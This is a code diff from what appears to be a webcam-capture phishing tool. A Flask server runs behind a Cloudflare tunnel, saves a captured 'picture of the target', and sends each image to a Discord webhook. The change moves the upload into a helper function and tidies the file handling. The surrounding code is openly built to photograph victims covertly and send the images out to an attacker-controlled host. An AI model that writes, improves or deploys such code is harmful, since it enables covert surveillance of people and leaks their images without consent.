@@ -12,7 +12,8 @@ import time
 from flaredantic import FlareTunnel, FlareConfig
 from flask import Flask, request, Response, send_from_directory
 import signal
-from utils import get_file_data, update_webhook, check_and_get_webhook_url, DISCORD_WEBHOOK_FILE_NAME
+from utils import (get_file_data, update_webhook, check_and_get_webhook_url,
+                   send_webhook_image, DISCORD_WEBHOOK_FILE_NAME)
 from admin_panel import admin_bp, get_secret_key, apply_preview, ADMIN_USER, ADMIN_PASS
 
 # Global flag to handle graceful shutdown
@@ -81,8 +82,8 @@ def image():
     #print(f"{B}[+] {C}Picture of the target captured and saved")
 
     webhook_url = check_and_get_webhook_url(os.getcwd())
-    files = {'image': open(f'{os.getcwd()}/{f}', 'rb')}
-    response = requests.post(webhook_url, files=files)
+    with open(os.path.join(os.getcwd(), f), 'rb') as fh:
+        send_webhook_image(webhook_url, fh.read(), f)
 
     return Response("%s saved and sent to Discord webhook" % f)
 
